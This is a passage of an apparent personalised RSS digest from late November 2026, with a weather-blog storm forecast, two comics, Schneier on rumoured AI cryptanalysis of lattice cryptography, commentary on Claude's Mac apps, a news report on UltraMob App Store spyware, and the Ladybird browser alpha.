src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEjgS-Z2uZbXfnx1G59n1dkcoKIhtXbUeWW3d_-4fijkqcPiAD0PINhpW6MV65SnhsVCcVy4u0jqQpeEVJCWaQz7G8MfbGS-18-qL_OTs93O8SFJ1XTyOTw4e5Iwbfo0j4t10mCbhMsPTutkijHmtY-AtLnVZCSgRYjc2pzzSSHOOqq2oq_duWQozn2tZg4/s320/Screenshot%202026-11-29%20at%204.55.22%E2%80%AFPM.png" width="320" /></span></a></div><div><span style="font-size: medium;"><br /></span></div><span style="font-size: medium;">Let me show you the latest European Center forecasts of sea-level pressure.</span><div><span style="font-size: medium;"><br /></span></div><div><span style="font-size: medium;">Tonight, the low is directly east of southern Oregon.</span></div><div><span style="font-size: medium;"><br /></span><div class="separator" style="clear: both; text-align: center;"><a href="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEjcyYrBP22vREFF_rtMNa1fYD9RzHX6LfuhjVAiKw_P352Q6GpOpxpjrkF4cFf2uIAIUcO8ULfynuEn5QxfCOGIQA5JJYOkySnLb3qnmEHh_dsoKYa6rhuJagdCO7ECrxrQEeS64tTsnP7nvOKkV_TkYtE4-FycAeMQUhI16hU2JtLsK1qLy_9c_pNs_V8/s1210/Screenshot%202026-11-29%20at%205.04.13%E2%80%AFPM.png" style="margin-left: 1em; margin-right: 1em;"><span style="font-size: medium;"><img border="0" height="275" src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEjcyYrBP22vREFF_rtMNa1fYD9RzHX6LfuhjVAiKw_P352Q6GpOpxpjrkF4cFf2uIAIUcO8ULfynuEn5QxfCOGIQA5JJYOkySnLb3qnmEHh_dsoKYa6rhuJagdCO7ECrxrQEeS64tTsnP7nvOKkV_TkYtE4-FycAeMQUhI16hU2JtLsK1qLy_9c_pNs_V8/s320/Screenshot%202026-11-29%20at%205.04.13%E2%80%AFPM.png" width="320" /></span></a></div><div class="separator" style="clear: both; text-align: center;"><span style="font-size: medium;"><br /></span></div><div class="separator" style="clear: both; text-align: left;"><span style="font-size: medium;">Tomorrow morning it will be off the northern Oregon Coast.</span></div><div><span style="font-size: medium;"><br /></span></div><div class="separator" style="clear: both; text-align: center;"><span style="font-size: medium;"><img border="0" height="225" src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEik2YPw2JBebU7s0hj6NNIsVYPc0qFu54skLli-1lcaAIvBVWOcf0wEv8QclAr-0lIBvnZjTf4qehYiJFfLELZcd53K1Yq779MGc7OIRTFnIAHJRX_Kuc5-CMJOyVlvlKb-_HgF4Fe13tvEbdUdIzpuR5veAl5tUPIOVjKj__6-_tZyw_ooL17X8f59wAw/s320/Screenshot%202026-11-29%20at%205.04.33%E2%80%AFPM.png" width="320" /></span></div><div class="separator" style="clear: both; text-align: center;"><span style="font-size: medium;"><br /></span></div><span style="font-size: medium;">&nbsp;By tomorrow dinnertime, the low will have weakened and moved just north of the Olympic Peninsula.&nbsp; That is when western Washington will get breezy.</span></div><div><span style="font-size: medium;"><br /></span><div class="separator" style="clear: both; text-align: center;"><a href="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEgAV82nU3b3AWihVjiNUGgaypVWgtu32TTzF8RhAsiePb9jX2meU-E5iDj8Xtkq2rhyWyihZU8l7GgME2fWvTR2OcB1lK8vMOmoqH5aI-RwqkEiC5_yifsZNkhxkcXqUoh19AmwdtoyWajYOaIjkScGLMeNWVzj9ufDvwwAnOADrWaSANI8akzMuE6MQo8/s1486/Screenshot%202026-11-29%20at%205.05.29%E2%80%AFPM.png" style="margin-left: 1em; margin-right: 1em;"><span style="font-size: medium;"><img border="0" height="203" src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEgAV82nU3b3AWihVjiNUGgaypVWgtu32TTzF8RhAsiePb9jX2meU-E5iDj8Xtkq2rhyWyihZU8l7GgME2fWvTR2OcB1lK8vMOmoqH5aI-RwqkEiC5_yifsZNkhxkcXqUoh19AmwdtoyWajYOaIjkScGLMeNWVzj9ufDvwwAnOADrWaSANI8akzMuE6MQo8/s320/Screenshot%202026-11-29%20at%205.05.29%E2%80%AFPM.png" width="320" /></span></a></div><div><span style="font-size: medium;"><br /></span></div><span style="font-size: medium;">Strong winds will move up the coast with the storm.&nbsp; The strongest gusts will be on the southern Oregon Coast, reaching 70 knots.&nbsp; The Western Washington interior should see gusts to around 40 knots.&nbsp; Not the end of the world, but there will be limited power outages.</span></div><div><span style="font-size: medium;"><br /></span></div><div><div class="separator" style="clear: both; text-align: center;"><a href="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEg1_O4VZzflK6gWQMT2rLbXWBYapoJdBpVpLn9Ia0zZqJBU2i5P7YKpWRgL-CSKWKqzCv-eLkERpJA97AV1vP7Ao5CAxC9C6cpwi4KNaanKZnwjXqUn73oZdJPXMGhL2_1DwHIQ1GrujA-LraSGaqjvFSYtyYFx3kvfLX_MSmfGOQPP0scuyTjU7GHBHnw/s984/ecmwf-deterministic-washington-gust_swath_mph-6126400.png" style="margin-left: 1em; margin-right: 1em;"><span style="font-size: medium;"><img border="0" height="404" src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEg1_O4VZzflK6gWQMT2rLbXWBYapoJdBpVpLn9Ia0zZqJBU2i5P7YKpWRgL-CSKWKqzCv-eLkERpJA97AV1vP7Ao5CAxC9C6cpwi4KNaanKZnwjXqUn73oZdJPXMGhL2_1DwHIQ1GrujA-LraSGaqjvFSYtyYFx3kvfLX_MSmfGOQPP0scuyTjU7GHBHnw/w491-h404/ecmwf-deterministic-washington-gust_swath_mph-6126400.png" width="491" /></span></a></div><div><span style="font-size: medium;"><br /></span></div><span style="font-size: medium;">Here in Seattle, the most sophisticated wind prediction system is <b>Seattle WindWatch.&nbsp;</b> Its forecasts are based on an ensemble of many forecasts, allowing it to examine forecast uncertainty.&nbsp;&nbsp;</span></div><div><span style="font-size: medium;"><br /></span></div><div><span style="font-size: medium;">The latest WindWatch prediction for maximum gusts suggests the most problematic period in Seattle will be late tomorrow afternoon and evening.</span></div><div><span style="font-size: medium;"><br /></span></div><div><div><div class="separator" style="clear: both; text-align: center;"><a href="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEhOXMxl-Tx6vMTJPHKBTmjG-A2A5JEEQ8_N1omSw_jhLVvAYPyYpipi8_0by10EGTBqOVBHrjpbYSRQtY_VyKhcdl3XRNvanyEK72JIdCODooeSYhTLa9Ef6BrM3kmeawwGcWNJmiXcaCvdE-dYk4nKiS-AeVfAhRZty2eFnMXT48RQy7VWY6SbrH7i5YY/s2180/Screenshot%202026-11-29%20at%2010.47.43%E2%80%AFPM.png" style="margin-left: 1em; margin-right: 1em;"><img border="0" height="297" src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEhOXMxl-Tx6vMTJPHKBTmjG-A2A5JEEQ8_N1omSw_jhLVvAYPyYpipi8_0by10EGTBqOVBHrjpbYSRQtY_VyKhcdl3XRNvanyEK72JIdCODooeSYhTLa9Ef6BrM3kmeawwGcWNJmiXcaCvdE-dYk4nKiS-AeVfAhRZty2eFnMXT48RQy7VWY6SbrH7i5YY/w614-h297/Screenshot%202026-11-29%20at%2010.47.43%E2%80%AFPM.png" width="614" /></a></div><br /></div><span style="font-size: medium;">I don't want to hype this... There is a lot of uncertainty, and most of the strongest winds are in the high 30s mph.<br /></span><p><span style="font-size: medium;">The total precipitation will be substantial, particularly in Oregon and northern CA, with amounts reaching 3+ inches.&nbsp; Very welcome.</span></p><div class="separator" style="clear: both; text-align: center;"><a href="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEjKI7oMYtR-YFO5cQVvUeVcZRiEhD9rhFoHyEoGsKehtWYbHcz1z8aKECpeUPLckzS8VvZ5Im1exf818KdWTSXTzqwOJfDD1j954iiOkVpyVHCOJF-Hnj3khjJywg4rj_Km-LuAKO_NrPQN66YIZmVnEUZBIuNzzr0Hb6fwrfXjwRr14dGPn4B4YCv5Cho/s1468/Screenshot%202026-11-29%20at%207.28.08%E2%80%AFPM.png" style="margin-left: 1em; margin-right: 1em;"><span style="font-size: medium;"><img border="0" height="429" src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEjKI7oMYtR-YFO5cQVvUeVcZRiEhD9rhFoHyEoGsKehtWYbHcz1z8aKECpeUPLckzS8VvZ5Im1exf818KdWTSXTzqwOJfDD1j954iiOkVpyVHCOJF-Hnj3khjJywg4rj_Km-LuAKO_NrPQN66YIZmVnEUZBIuNzzr0Hb6fwrfXjwRr14dGPn4B4YCv5Cho/w505-h429/Screenshot%202026-11-29%20at%207.28.08%E2%80%AFPM.png" width="505" /></span></a></div><span style="font-size: medium;">&nbsp;</span></div><div><span style="font-size: medium;">Enjoy a typical November storm, which should substantially help to restore our water resources.&nbsp;</span><p><br /></p></div>]]></content:encoded>
-</item>
-<item>
-<title>Home Advice</title>
-<link>https://xkcd.com/3331/</link>
-<guid isPermaLink="false">ffef3de95bc0354b</guid>
-<pubDate>Tue, 01 Dec 2026 00:18:05 +0000</pubDate>
-<author>xkcd.com</author>
-<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; On your always-include list. (score 10)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;xkcd.com&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;&lt;/p&gt;</description>
-<content:encoded><![CDATA[<p><b>Why:</b> On your always-include list. (score 10)<p>From <b>xkcd.com</b>.</p><hr/><img alt="'Hi, I can recommend the sprinkler model I used when I had that same problem with a wooden crate in my basement.'" src="https://imgs.xkcd.com/comics/home_advice.png" title="'Hi, I can recommend the sprinkler model I used when I had that same problem with a wooden crate in my basement.'" /><p><em>'Hi, I can recommend the sprinkler model I used when I had that same problem with a wooden crate in my basement.'</em></p><p><a href="https://www.explainxkcd.com/wiki/index.php/3331">Still not sure? Explain this comic</a></p>]]></content:encoded>
-</item>
-<item>
-<title>Calvin and Hobbes - 2026-11-30</title>
-<link>https://www.gocomics.com/calvinandhobbes/2026/11/30</link>
-<guid isPermaLink="false">854b3f292ad551d9</guid>
-<pubDate>Tue, 01 Dec 2026 00:18:05 +0000</pubDate>
-<author>Calvin and Hobbes</author>
-<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; On your always-include list. (score 10)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Calvin and Hobbes&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Comic strip for 2026-11-30 Calvin and Hobbes&lt;/p&gt;</description>
-<content:encoded><![CDATA[<p><b>Why:</b> On your always-include list. (score 10)<p>From <b>Calvin and Hobbes</b>.</p><hr/><div class="comic-gallery" style="text-align: center; margin: 10px auto;">
-<p style="margin-bottom: 15px; font-style: italic;">Comic strip for 2026-11-30</p>
-    <div class="comic-panel" style="margin: 15px 0;">
-        <img alt="Calvin and Hobbes" src="https://featureassets.gocomics.com/assets/79e7c7709e3a013fcbbe005056a9545d?optimizer=image&amp;width=2800&amp;quality=85" style="height: auto;" />
-        <div class="panel-description" style="font-size: 0.9em; color: #666; margin-top: 5px; font-style: italic;">Calvin and Hobbes</div>
-    </div>
-</div>]]></content:encoded>
-</item>
-<item>
-<title>Will AI Break Cryptography This Week?</title>
-<link>https://www.schneier.com/blog/archives/2026/11/will-ai-break-cryptography-this-week.html</link>
-<guid isPermaLink="false">508328e3420e58b5</guid>
-<pubDate>Tue, 01 Dec 2026 00:18:05 +0000</pubDate>
-<author>Schneier on Security</author>
-<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; Schneier on the rumored AI cryptanalysis breakthrough and the new Cryptography Incident Review Group, squarely in your crypto board world. (score 9)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Schneier on Security&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Rumors are swirling about some cryptanalytic breakthrough from one of the AI frontier models. Meanwhile, the newly formed Cryptography Incident Review Group (CIRG) will review any cryptanalytic results discovered by AI systems. The list of names implies that the sorts of results they are expecting are more related to public-key cryptography than to symmetric cryptography. I a I have no inside knowledge—annoyingly!—but here are my thoughts: One, there is a big difference between a publishable cry&lt;/p&gt;</description>
-<content:encoded><![CDATA[<p><b>Why:</b> Schneier on the rumored AI cryptanalysis breakthrough and the new Cryptography Incident Review Group, squarely in your crypto board world. (score 9)<p>From <b>Schneier on Security</b>.</p><hr/><p><a href="https://www.theguardian.com/technology/2026/nov/28/ai-artificial-intelligence-encryption-global-chaos">Rumors</a> <a href="https://securityboulevard.com/2026/11/ai-cryptography-rumors-stir-security-concerns-as-experts-form-review-group/">are</a> <a href="https://www.technologyreview.com/2026/11/30/1150115/explain-ai-potential-threat-encryption/">swirling</a> <a href="https://science.slashdot.org/story/26/11/29/0446218/as-ai-solves-more-math-problems-experts-wonder-if-ai-labs-are-sitting-on-cryptography-related-findings">about</a> some cryptanalytic breakthrough from one of the AI frontier models.</p>
-<p>Meanwhile, the newly formed <a href="https://cirg.org/">Cryptography Incident Review Group</a> (CIRG) will <a href="https://cyberscoop.com/cryptography-incident-review-group-ai-encryption-rumors/">review</a> any cryptanalytic results discovered by AI systems. The list of names implies that the sorts of results they are expecting are more related to public-key cryptography than to symmetric cryptography. I a</p>
-<p>I have no inside knowledge&#8212;annoyingly!&#8212;but here are my thoughts:</p>
-<p>One, there is a big difference between a publishable cryptanalytic result, even one that is a bombshell to the field, and a result that breaks operational traffic. Cryptographers are very conservative algorithm designers. We assume cryptanalytic breakthroughs when we design algorithms.</p>
-<p>Two, public-key algorithms are more vulnerable than symmetric algorithms: block and stream ciphers, hash functions. Former Bletchly Park cryptanalyst Ian Cassells once said that &#8220;cryptography is a mixture of mathematics and muddle, and without the muddle the mathematics can be used against you.&#8221; Public-key cryptography has a much higher math-to-muddle ratio&#8212;making those algorithms easier targets for superhuman mathematical research techniques.</p>
-<p>Three: Of those, the new post-quantum lattice-based algorithms are easier targets than algorithms that have been around since the 1970s like RSA and Diffie-Hellman. The security of lattice systems is still a relatively new field of study, unlike factoring and the discrete log problem. Elliptic curve systems are somewhere in the middle.</p>
-<p>Moxie Marlinspike has a good <a href="https://x.com/moxie/status/2127124315019903338?a=8Yk8Ky9sOGhXHAeOQQE&#038;s=20">commentary</a> about why he thinks factoring is not suddenly about to become easy:</p>
-<blockquote><p>I think this is one of the major things that is changing with LLMs. LLMs can draw on knowledge across more specialties than any individual human, so it is possible for LLMs to connect different areas of understanding in order to yield new results. While I am very much not a mathematician, my sense is that this is a part of what is happening with new AI math results: connecting ideas across several previously-specialized areas of math to develop new constructions. </p>
-<p>Factoring, however, presents a different research environment. Its basic challenge (recovering the prime factors of a large composite number) is extremely simple to state and very widely understood. It has attracted attention for centuries, and its importance to cryptography has highlighted the incentive to look for shortcuts for decades. To me, this means that it may offer fewer opportunities created by neglected connections between fields, just because it is so much more likely that someone could already conclude &#8220;oh, factoring!&#8221; after an incremental advance in an unrelated specialty.</p></blockquote>
-<p>Four, we&#8217;ve been here before. I wrote <a href="https://www.schneier.com/essays/archives/2018/09/cryptography_after_t.html">this</a> in 2018, in response to fears that quantum-computing will break public-key cryptography. The point still stands:</p>
-<blockquote><p>If that happens, we will face a world without strong public-key cryptography. That would be a huge blow to security and would break a lot of stuff we currently do, but we could adapt. In the 1980s, Kerberos was an all-symmetric authentication and encryption system. More recently, the GSM cellular standard does both authentication and key distribution­at scale­with only symmetric cryptography. Yes, those systems have centralized points of trust and failure, but it’s possible to design other systems that use both secret splitting and secret sharing to minimize that risk. (Imagine that a pair of communicants get a piece of their session key from each of five different key servers.) The ubiquity of communications also makes things easier today. We can use out-of-band protocols where, for example, your phone helps you create a key for your computer. We can use in-person registration for added security, maybe at the store where you buy your smartphone or initialize your Internet service. Advances in hardware may also help to secure keys in this world. I’m not trying to design anything here, only to point out that there are many design possibilities. We know that cryptography is all about trust, and we have a lot more techniques to manage trust than we did in the early years of the Internet. Some important properties like forward secrecy will be blunted and far more complex, but as long as symmetric cryptography still works, we’ll still have security. </p>
-<p>[&#8230;]</p>
-<p>While there are several mathematical theories that underpin the one-wayness we use in cryptography, proving the validity of those theories is in fact one of the great open problems in computer science. Just as it is possible for a smart cryptographer to find a new trick that makes it easier to break a particular algorithm, we might imagine aliens with sufficient mathematical theory to break all encryption algorithms. To us, today, this is ridiculous. Public-key cryptography is all number theory, and potentially vulnerable to more mathematically inclined aliens. Symmetric cryptography is so much nonlinear muddle, so easy to make more complex, and so easy to increase key length, that this future is unimaginable. Consider an AES variant with a 512-bit block and key size, and 128 rounds. Unless mathematics is fundamentally different than our current understanding, that&#8217;ll be secure until computers are made of something other than matter and occupy something other than space.</p>
-<p>But if the unimaginable happens, that would leave us with cryptography based solely on information theory: one-time pads and their variants. This would be a huge blow to security. One-time pads might be theoretically secure, but in practical terms they are unusable for anything other than specialized niche applications. Today, only crackpots try to build general-use systems based on one-time pads­and cryptographers laugh at them, because they replace algorithm design problems (easy) with key management and physical security problems (much, much harder). In our alien-ridden science-fiction future, we might have nothing else.</p>
-<p>Against these godlike aliens, cryptography will be the only technology we can be sure of. Our nukes might refuse to detonate and our fighter jets might fall out of the sky, but we will still be able to communicate securely using one-time pads. There’s an optimism in that.</p></blockquote>
-<p>EDITED TO ADD: <a href="https://cirgrgrgrgrgrg.org/">This</a> is amusing.</p>
-<p>EDITED TO ADD: <a href="https://x.com/kaepora/status/2127356379153211694?s=46">More</a>:</p>
-<blockquote><p>I&#8217;ve obtained a copy of the cryptanalytic result that Anthropic plans to publish this week.</p>
-<p>Yes, there is a result. Yes, it&#8217;s very significant.</p>
-<p>[&#8230;]</p>
-<p>But yes, there is something behind the rumors, and I truly have no idea where the process of scientific research is heading, as, from what I can see, this deeply remarkable cryptographic result seems to have been entirely discovered by prompting Claude.</p>
-<p>I will say that the result does not concern RSA; I think it&#8217;s okay to defuse that rumor since it was silly to begin with.</p></blockquote>
-<p>EDITED TO ADD: <a href="https://x.com/AndrewCurran_/status/2127127873802911864">More</a> possible info, also pointing at lattice systems:</p>
-<blockquote><p>Anthropic has made a major breakthrough in theoretical cryptanalysis. The results were presented less than two weeks ago, on November 17th, at an invitation-only gathering called the Lattice Frontier Workshop &#8211; convened behind closed doors at MIT CSAIL, with NIST’s post-quantum standards specialists sitting on a Day 1 panel on &#8216;Responsible (Non)Disclosure.&#8217; On Day 2 at noon, the schedule listed a thirty-minute panel titled &#8216;Understanding the Anthropic results.&#8217; That line has now been scrubbed and simply reads &#8216;Discussion.&#8217; I will post screenshots below.</p>
-<p>[&#8230;]</p>
-<p>Yesterday, a brand-new 21-member body called the Cryptography Incident Review Group (screenshot below) went live with a single placeholder URL: &#8216;Forthcoming statement.&#8217; Every single academic organizer, host, and speaker named on the MIT workshop schedule &#8211; 14 of 14 &#8211; is a founding member of this new group.</p></blockquote>
-<p>More evidence&#8212;if you can even call it that&#8212;that this is related to lattice-based cryptosystems, perhaps even the ones that are current NIST standards. This is a good thing; we need a lot more cryptanalysis of those systems.</p>
-<p>The defense here is the same whether we&#8217;re talking about quantum computers, advanced AI mathematicians, or very smart humans: crypto agility. We need systems that are easily able to swap in new cryptographic algorithms. This requirement hasn&#8217;t changed in decades.</p>
-<p>EDITED TO ADD: <i>The Guardian</i> is <a href="https://www.theguardian.com/technology/2026/nov/30/anthropic-to-announce-it-has-cracked-encryption-designed-to-protect-against-quantum-computers">reporting</a> that Anthropic has a cryptanalytic result against ML-KEM, a lattice-based algorithm that is a NIST post-quantum encryption standard. Also, that the attack requires a quantum computer. We don&#8217;t have one of those in anything but toy versions yet.</p>]]></content:encoded>
-</item>
-<item>
-<title>A Closer Look at Claude’s Mac ‘Apps’</title>
-<link>https://daringfireball.net/linked/2026/11/30/a-closer-look-at-claudes-mac-apps</link>
-<guid isPermaLink="false">5c6b4fd49f262263</guid>
-<pubDate>Tue, 01 Dec 2026 00:18:05 +0000</pubDate>
-<author>Daring Fireball</author>
-<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; Gruber on how Claude&amp;#x27;s Mac apps are built, where AI meets thoughtful Mac software. (score 8)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Daring Fireball&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Federico Viticci, writing at MacStories: Now, the way Anthropic made this happen can be debated, but I think the system is based on some clever engineering and savvy lock-in strategy. First, for these apps to work, you need the main Claude app to be installed and logged in with your account. These apps require the main Claude process to be running because every action they perform is actually handled by the Claude app behind the scenes, including permissions such as Full Disk Access. [...] Cruci&lt;/p&gt;</description>
-<content:encoded><![CDATA[<p><b>Why:</b> Gruber on how Claude&#x27;s Mac apps are built, where AI meets thoughtful Mac software. (score 8)<p>From <b>Daring Fireball</b>.</p><hr/>
-<p>Federico Viticci, writing at MacStories:</p>
-
-<blockquote>
-  <p>Now, the way Anthropic made this happen can be debated, but I
-think the system is based on some clever engineering and savvy
-lock-in strategy. First, for these apps to work, you need the main
-Claude app to be installed and logged in with your account. These
-apps require the main Claude process to be running because every
-action they perform is actually handled by the Claude app behind
-the scenes, including permissions such as Full Disk Access. [...]</p>
-
-<p>Crucially, these are <em>not</em> native apps created with Swift or
-SwiftUI: they’re HTML apps, wrapped inside an Electron shim, which
-is entirely managed by Claude’s Chromium process for Electron.
-It’s somewhat reminiscent of Raycast’s <a href="https://www.glaze.app/">Glaze</a> product,
-which uses Vite/React web apps, rendered inside Apple’s
-<a href="https://developer.apple.com/documentation/webkit/wkwebview">WKWebView</a>, wrapped in a custom Swift shell. (Glaze also
-added the ability to <a href="https://www.glaze.app/changelog/0-13-0-0">integrate native Swift modules</a> into
-their apps; I expect Anthropic to add this too.) [...]</p>
-
-<p>Liquid Glass is faked with CSS (incredible), everything is
-designed in HTML (not a surprise, given how much Claude <em>loves</em>
-<a href="https://simonwillison.net/2026/May/8/unreasonable-effectiveness-of-html/">pretty HTML artifacts</a>), and all code routes through Electron
-via the main Claude app.</p>
-</blockquote>
-
-<p>I don’t mind the fact that they’re shims that depend on the full Claude app being installed and running. What I don’t like is faking the look of native apps. If they want these apps to look native, they should generated small native Mac apps. If they want to generate small web apps, they should look like web apps, like Claude itself.</p>
-
-<p>Anyway, the whole thing is a splendid write-up from Viticci. I was very curious about this feature when it dropped last week, and this one article pretty much answered all of my questions about it.</p>
-
-<p class="x-netnewswire-hide" style="padding-top: 1.5em;"><em>Link: <strong><a href="https://www.macstories.net/stories/a-closer-look-at-claudes-mac-apps/">macstories.net/stories/a-closer-look-at-claudes-mac-apps/</a></strong></em></p>
-]]></content:encoded>
-</item>
-<item>
-<title>UltraMob Government Malware in the App Store</title>
-<link>https://mjtsai.com/blog/2026/11/30/ultramob-government-malware-in-the-app-store/</link>
-<guid isPermaLink="false">c96bb243f84d6b81</guid>
-<pubDate>Tue, 01 Dec 2026 00:18:05 +0000</pubDate>
-<author>Michael Tsai</author>
-<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; Government spyware sat in the App Store for months, a real dent in Apple&amp;#x27;s review security story. (score 8)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Michael Tsai&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Lorenzo Franceschi-Bicchierai (Mastodon, Hacker News): A little-known Italian surveillance company snuck spyware onto the Apple App Store where it remained for six months, with Apple only removing the malicious app after researchers warned it about the issue. The surveillance company makes spyware for government clients, and its malware was capable of turning on a phone’s […]&lt;/p&gt;</description>
-<content:encoded><![CDATA[<p><b>Why:</b> Government spyware sat in the App Store for months, a real dent in Apple&#x27;s review security story. (score 8)<p>From <b>Michael Tsai</b>.</p><hr/><p><a href="https://www.404media.co/government-malware-was-just-sitting-on-the-apple-app-store-for-months/">Lorenzo Franceschi-Bicchierai</a> (<a href="https://infosec.exchange/@lorenzofb/117706615695722333">Mastodon</a>, <a href="https://news.ycombinator.com/item?id=50706063">Hacker News</a>):</p>
-<blockquote cite="https://www.404media.co/government-malware-was-just-sitting-on-the-apple-app-store-for-months/">
-<p>A little-known Italian surveillance company snuck spyware onto the Apple App Store where it remained for six months, with Apple only removing the malicious app after researchers warned it about the issue. The surveillance company makes spyware for government clients, and its malware was capable of turning on a phone&rsquo;s mic, tracking its location, accessing all photos and videos, and in some cases accessing the users&rsquo; WhatsApp chats.</p>
-<p>[&#8230;]</p>
-<p>The iOS version of UltraMob was disguised as an app called MySupport, which promised Italian users to help them figure out &ldquo;what&rsquo;s really happening to your network and call.&rdquo; That included displaying nearby cell towers on a map &ldquo;to identify potential issues related to coverage and signal quality,&rdquo; run audio tests &ldquo;to check call quality,&rdquo; and &ldquo;measure the speed and stability of your internet connection.&rdquo;</p>
-<p>[&#8230;]</p>
-<p>In particular, in order to remain stealthy and not alert the target, Ultramob played a silent MP3 file when the iPhone&rsquo;s microphone was off, to prevent the app from being suspended and retain its ability to keep recording in the background, and it stopped recording once the phone was unlocked, the researchers found.</p>
-</blockquote>
-<p>It was mostly social engineering, getting the user to grant it permissions under false pretenses, but the WhatsApp data was accessed via a sandbox exploit.</p>
-
-<p>Previously:</p>
-<ul>
-<li><a href="https://mjtsai.com/blog/2026/11/09/nudification-guidelines-and-terminating-developer-accounts/">Nudification Guidelines and Terminating Developer Accounts</a></li>
-<li><a href="https://mjtsai.com/blog/2026/09/30/the-app-store-review-process-needs-fixing/">The App Store Review Process Needs Fixing</a></li>
-<li><a href="https://mjtsai.com/blog/2022/04/26/video-conferencing-apps-send-audio-when-muted/">Video Conferencing Apps Send Audio When Muted</a></li>
-<li><a href="https://mjtsai.com/blog/2010/08/03/ios-background-app-kludge/">iOS Background App Kludge</a></li>
-</ul>]]></content:encoded>
-</item>
-<item>
-<title>Ladybird Is Now in Alpha</title>
-<link>https://daringfireball.net/linked/2026/11/29/ladybird-alpha</link>
-<guid isPermaLink="false">6e17c4ec81bc0295</guid>
-<pubDate>Tue, 01 Dec 2026 00:18:05 +0000</pubDate>
-<author>Daring Fireball</author>
-<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; Ladybird, the from-scratch independent browser, ships its first alpha for macOS. (score 7)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Daring Fireball&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Andreas Kling: Hello friends! Ladybird is now in alpha. You can download it for macOS and Linux. I’ve been looking forward to writing this post for a long time. :^) Ladybird is a browser with a new engine. The engine is our own, built from the ground up, and not a fork. The browser around it is modest, but functional. This is an alpha, so some websites won’t work, and it will crash sometimes. When that happens, tell us! You can report a broken site from inside the browser. After a crash, you can&lt;/p&gt;</description>
-<content:encoded><![CDATA[<p><b>Why:</b> Ladybird, the from-scratch independent browser, ships its first alpha for macOS. (score 7)<p>From <b>Daring Fireball</b>.</p><hr/>
-<p>Andreas Kling:</p>
-
-<blockquote>
-  <p>Hello friends! Ladybird is now in alpha. You can <a href="https://ladybird.org/download/">download it</a> for
-macOS and Linux.</p>
-
-<p>I’ve been looking forward to writing this post for a long
-time. :^)</p>
-
-<p>Ladybird is a browser with a new engine. The engine is our own,
-built from the ground up, and not a fork. The browser around it is
-modest, but functional.</p>
-
-<p>This is an alpha, so some websites won’t work, and it will crash
-sometimes. When that happens, tell us! You can report a broken
-site from inside the browser. After a crash, you can read the
-crash report and decide whether to send it. Our <a href="https://ladybird.org/privacy/">privacy policy</a>
-has the details.</p>
-</blockquote>
-
-<p>From the project’s <a href="https://ladybird.org/#faq">FAQ</a>:</p>
-
-<blockquote>
-  <p>The focus of the Ladybird project is to build a new browser engine
-from the ground up. We don’t use code from Blink, WebKit, Gecko,
-or any other browser engine.</p>
-</blockquote>
-
-<p>I took it for a quick spin around the block. It’s fast, and the sites I tried all rendered seemingly perfectly. It also seems efficient. An all-new-from-scratch web rendering engine — including the JavaScript and WebAssembly engines — is, to say the least, a mind-boggling undertaking. There really are only three modern web engines: Mozilla’s Gecko, Apple’s WebKit, and Google’s Blink — and <a href="https://blog.chromium.org/2013/04/blink-rendering-engine-for-chromium.html">Blink was forked from WebKit in 2013</a>. And <a href="https://marc.info/?l=kfm-devel&amp;m=104197092318639&amp;w=2">WebKit itself was forked from the KDE project’s KHTML in 2003</a>. I think it’s fair to say that Ladybird is the first new-from-scratch rendering engine since the 1990s. Impressive. I’m very glad the project exists and is proceeding apace.</p>
-
-<p>As a practical matter, though, I can’t say it’s all that appealing. The browser chrome looks like a Chromium browser (tabs have close buttons on the right, gross; the Settings and About “windows” are rendered as HTML in browser tabs; etc.). Drag-and-drop doesn’t seem to work.</p>
-
-<p>But it’s a good thing for the web to have another implementation, especially from a project that isn’t led by companies like Apple and Google. Ladybird is genuinely independent.</p>
-
-<p class="x-netnewswire-hide" style="padding-top: 1.5em;"><em>Link: <strong><a href="https://ladybird.org/posts/alpha/">ladybird.org/posts/alpha/</a></strong></em></p>
-]]></content:encoded>
-</item>
-<item>
-<title>Siri AI Is Getting Better at the News, Thanks to Big Media Partners</title>
-<link>https://www.macstories.net/news/siri-ai-is-getting-better-at-the-news-thanks-to-big-media-partners/</link>
-<guid isPermaLink="false">b91c7ddb9ce6560b</guid>
-<pubDate>Tue, 01 Dec 2026 00:18:05 +0000</pubDate>
-<author>MacStories</author>
